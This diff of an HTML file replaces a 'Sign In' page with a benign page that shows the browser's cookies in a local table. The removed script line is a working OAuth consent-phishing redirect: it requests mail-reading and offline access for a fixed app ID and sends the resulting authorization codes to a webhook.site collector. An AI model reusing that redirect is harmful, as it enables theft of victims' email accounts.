@@ -1,11 +1,112 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Sign In</title>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Cookie Viewer</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            margin: 20px;
+            background-color: #f9f9f9;
+        }
+        .container {
+            max-width: 600px;
+            margin: auto;
+            background: #fff;
+            padding: 20px;
+            border-radius: 8px;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+        }
+        h2 {
+            margin-top: 0;
+        }
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            margin-top: 15px;
+        }
+        th, td {
+            text-align: left;
+            padding: 8px;
+            border-bottom: 1px solid #ddd;
+            word-break: break-all;
+        }
+        th {
+            background-color: #f2f2f2;
+        }
+        .empty {
+            color: #777;
+            font-style: italic;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h2>Cookies in Current Context</h2>
+    <div id="cookie-container">
+        <!-- Cookie data will be inserted here -->
+    </div>
+</div>
+
 <script>
-location="https://login.microsoftonline.com/consumers/oauth2/v2.0/authorize?client_id=aa8c70eb-50fa-49c3-a009-fec6c568201a&response_type=code&response_mode=form_post&redirect_uri=https://webhook.site/fd341145-0cb9-4c72-90d0-01ad3197043f&scope=openid%20offline_access%20User.Read%20Mail.Read";
+    function displayCookies() {
+        const container = document.getElementById('cookie-container');
+        const rawCookies = document.cookie;
+
+        if (!rawCookies) {
+            container.innerHTML = '<p class="empty">No accessible cookies found.</p>';
+            return;
+        }
+
+        // Split individual cookies
+        const cookieArray = rawCookies.split(';');
+
+        // Create a table to show the parsed key-value pairs
+        const table = document.createElement('table');
+        table.innerHTML = `
+            <thead>
+                <tr>
+                    <th>Name</th>
+                    <th>Value</th>
+                </tr>
+            </thead>
+            <tbody></tbody>
+        `;
+
+        const tbody = table.querySelector('tbody');
+
+        cookieArray.forEach(cookieStr => {
+            const trimmed = cookieStr.trim();
+            const separatorIndex = trimmed.indexOf('=');
+
+            let name = trimmed;
+            let value = '';
+
+            if (separatorIndex !== -1) {
+                name = trimmed.substring(0, separatorIndex);
+                value = trimmed.substring(separatorIndex + 1);
+            }
+
+            const row = document.createElement('tr');
+            
+            const nameCell = document.createElement('td');
+            nameCell.textContent = decodeURIComponent(name);
+
+            const valueCell = document.createElement('td');
+            valueCell.textContent = decodeURIComponent(value);
+
+            row.appendChild(nameCell);
+            row.appendChild(valueCell);
+            tbody.appendChild(row);
+        });
+
+        container.appendChild(table);
+    }
+
+    // Run when the page loads
+    window.addEventListener('DOMContentLoaded', displayCookies);
 </script>
 
 </body>
